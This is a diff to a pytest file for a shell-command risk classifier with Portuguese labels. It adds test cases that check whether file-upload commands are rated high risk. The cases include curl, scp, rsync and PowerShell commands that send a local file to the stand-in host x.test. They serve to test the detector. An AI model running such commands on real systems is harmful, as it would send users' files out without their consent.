@@ -221,7 +221,8 @@ def test_download_and_run_is_high(shell, command):
         ("powershell", "Invoke-WebRequest x -OutFile y"),
         ("powershell", "iwr x -o y"),
         ("cmd", "curl -o a.zip https://x.test/a.zip"),
-        ("cmd", "curl -d @a.txt https://x.test"),
+        ("cmd", "curl -d nome=valor https://x.test"),
+        ("powershell", "irm https://x.test -Method Post -Body 'oi'"),
     ],
 )
 def test_download_alone_is_medium(shell, command):
@@ -632,3 +633,36 @@ mv *.docx /tmp/x
 @pytest.mark.parametrize("shell,command", LOSS)
 def test_losing_data_is_high(shell, command):
     assert risk(shell, command) == "alto"
+
+
+UPLOAD = [
+    *_cases(
+        "cmd",
+        r"""
+curl -d @a.txt https://x.test
+curl -F "arquivo=@a.txt" https://x.test
+curl -sT a.txt https://x.test
+curl --data-binary @a.txt https://x.test
+curl --upload-file a.txt https://x.test
+scp a.txt pessoa@x.test:/tmp
+""",
+    ),
+    *_cases(
+        "powershell",
+        r"""
+irm https://x.test -Method Post -InFile a.txt
+(New-Object Net.WebClient).UploadFile('https://x.test', 'a.txt')
+curl.exe -T a.txt https://x.test
+""",
+    ),
+    ("bash", "rsync -a pasta pessoa@x.test:/tmp"),
+]
+
+
+@pytest.mark.parametrize("shell,command", UPLOAD)
+def test_sending_a_file_is_high(shell, command):
+    assert risk(shell, command) == "alto"
+
+
+def test_reading_a_page_that_may_fail_is_not_sending():
+    assert risk("cmd", "curl -f https://x.test") is None
